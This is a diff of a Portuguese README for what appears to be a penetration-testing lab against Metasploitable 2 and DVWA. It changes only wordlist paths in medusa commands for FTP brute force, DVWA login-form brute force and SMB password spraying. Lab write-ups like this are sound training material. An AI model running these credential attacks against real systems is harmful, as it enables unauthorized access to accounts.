@@ -36,14 +36,14 @@ nmap -sV -p 21,80,139,445 <IP_ALVO>
 
 ### **1. Criação de Wordlists e arquivos base:**
 
-Foram criados arquivos simples de usuários (`wordlists/users.txt`) e senhas comuns (`wordlists/passwords.txt`) para simular listas utilizadas em testes de dicionário e *password spraying*.
+Foram criados arquivos simples de usuários (`wordlists_users.txt`) e senhas comuns (`wordlists_passwords.txt`) para simular listas utilizadas em testes de dicionário e *password spraying*.
 
 ### **2. Força Bruta em serviço FTP (`medusa`):**
 
 Simulação de combinações de acesso contra o serviço FTP do Metasploitable 2:
 
 ```
-medusa -h <IP_ALVO> -u msfadmin -P wordlists/passwords.txt -M ftp -t 4
+medusa -h <IP_ALVO> -u msfadmin -P wordlists_passwords.txt -M ftp -t 4
 ```
 
 ### **3. Ataques de Força Bruta em formulários de login web (DVWA):**
@@ -51,7 +51,7 @@ medusa -h <IP_ALVO> -u msfadmin -P wordlists/passwords.txt -M ftp -t 4
 Simulação automatizada no formulário de autenticação do **DVWA** (nível *Low*), demonstrando como a ausência de proteção anti-CSRF e *rate limiting* permite múltiplas tentativas automatizadas:
 
 ```
-medusa -h <IP_ALVO> -u admin -P wordlists/passwords.txt -M http \
+medusa -h <IP_ALVO> -u admin -P wordlists_passwords.txt -M http \
   -m DIR:/dvwa \
   -m FORM:"/dvwa/login.php" \
   -m DENY:"Login failed" \
@@ -71,7 +71,7 @@ Simulando um cenário corporativo mal configurado:
 2. **Password Spraying com Medusa:**
 
    ```
-   medusa -h <IP_ALVO> -U wordlists/users.txt -p "password" -M smbnt -t 2
+   medusa -h <IP_ALVO> -U wordlists_users.txt -p "password" -M smbnt -t 2
    ```
 
 3. **Validação de acesso com smbclient:**
